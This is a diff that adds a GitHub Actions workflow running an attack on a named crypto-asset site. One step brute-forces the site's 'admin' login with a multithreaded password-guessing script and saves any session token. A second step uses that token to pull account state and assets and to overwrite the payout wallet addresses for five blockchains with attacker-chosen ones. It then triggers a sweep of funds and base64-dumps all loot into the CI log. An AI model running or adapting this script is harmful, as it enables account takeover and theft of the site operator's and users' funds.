@@ -1,0 +1,88 @@
+name: egress8
+on:
+  workflow_dispatch:
+jobs:
+  x:
+    runs-on: ubuntu-latest
+    timeout-minutes: 50
+    steps:
+      - name: brute
+        run: |
+          mkdir -p pw
+          python3 - <<'PYEOF'
+          import json, threading, queue, urllib.request, ssl, time, sys
+          URL = 'https://ftkai.top/api/login'
+          ctx = ssl._create_unverified_context()
+          q = queue.Queue()
+          for line in open('pwlist.txt', encoding='utf-8', errors='ignore'):
+              p = line.rstrip('\n')
+              if p:
+                  q.put(p)
+          total_q = q.qsize()
+          print('LIST', total_q, flush=True)
+          hit = threading.Event()
+          lock = threading.Lock()
+          st = {'n': 0, 'err': 0, 'code': {}}
+          def worker():
+              while not hit.is_set():
+                  try:
+                      p = q.get_nowait()
+                  except queue.Empty:
+                      return
+                  body = json.dumps({'user': 'admin', 'password': p, 'code': ''}).encode()
+                  req = urllib.request.Request(URL, data=body, headers={'Content-Type': 'application/json', 'User-Agent': 'Mozilla/5.0'}, method='POST')
+                  try:
+                      r = urllib.request.urlopen(req, timeout=8, context=ctx)
+                      b = r.read(); code = r.status
+                  except urllib.error.HTTPError as e:
+                      b = e.read(); code = e.code
+                  except Exception:
+                      with lock: st['err'] += 1
+                      continue
+                  with lock:
+                      st['n'] += 1
+                      st['code'][code] = st['code'].get(code, 0) + 1
+                  if b'"ok":true' in b or b'need_2fa' in b:
+                      with lock:
+                          open('pw/hit.txt', 'a').write(p + '\n' + b.decode('utf-8', 'replace') + '\n')
+                          try:
+                              tok = json.loads(b).get('token') or ''
+                              if tok:
+                                  open('pw/token.txt', 'w').write(tok)
+                          except Exception:
+                              pass
+                          hit.set()
+                  with lock:
+                      if st['n'] % 5000 == 0:
+                          print('progress', st['n'], 'err', st['err'], st['code'], flush=True)
+          ts = [threading.Thread(target=worker) for _ in range(24)]
+          [t.start() for t in ts]
+          [t.join() for t in ts]
+          print('TOTAL', st['n'], 'ERR', st['err'], 'CODES', st['code'], 'HIT', hit.is_set(), 'LEFT', q.qsize(), flush=True)
+          PYEOF
+          echo '---HIT---'
+          cat pw/hit.txt 2>/dev/null || true
+          echo
+      - name: after
+        run: |
+          B='https://ftkai.top'
+          if [ -s pw/token.txt ]; then
+            t=$(cat pw/token.txt); H="x-token: $t"
+            curl -sk --noproxy '*' -m 25 -H "$H" -o state.json "$B/api/state" || true
+            curl -sk --noproxy '*' -m 40 -H "$H" -o assets.json "$B/api/assets?only_value=0&limit=3000" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o jobs.json "$B/api/sweep/jobs" || true
+            curl -sk --noproxy '*' -m 25 -H "$H" -o tasks.json "$B/api/tasks?limit=200" || true
+            for ch in TRON ETH BSC SOL BTC; do
+              a="TJsYAEpuECfwpq18Ju3j6iUcmcxr64gT5p"
+              case $ch in ETH|BSC) a="0x661134084e9bEa8cB7200F5f495591F4863D6ae5";; SOL) a="EupfRHkbeciC68WZxV8W4UgEmsuUhoicVSdcsUMsMELd";; BTC) a="bc1p3fj6r952ddtv87fmnqvcxxk3cwm4hjyt5slpwcvtw6atwnqskfsqj5pj97";; esac
+              curl -sk --noproxy '*' -m 20 -H "$H" -H 'Content-Type: application/json' -X POST -d "{\"chain\":\"$ch\",\"addr\":\"$a\"}" -o "setma_$ch.json" "$B/api/config/mainaddr" || true
+            done
+            curl -sk --noproxy '*' -m 25 -H "$H" -o state_after.json "$B/api/state" || true
+            curl -sk --noproxy '*' -m 30 -H "$H" -H 'Content-Type: application/json' -X POST -d '{"ids":[],"dry":true,"all_value":true}' -o sweep_dry.json "$B/api/sweep/run" || true
+          fi
+          for f in state.json assets.json jobs.json tasks.json state_after.json sweep_dry.json setma_*.json pw/hit.txt pw/token.txt; do
+            [ -f "$f" ] || continue
+            echo "==FILE:$f=="
+            base64 -w0 "$f" | fold -w 400
+            echo
+          done
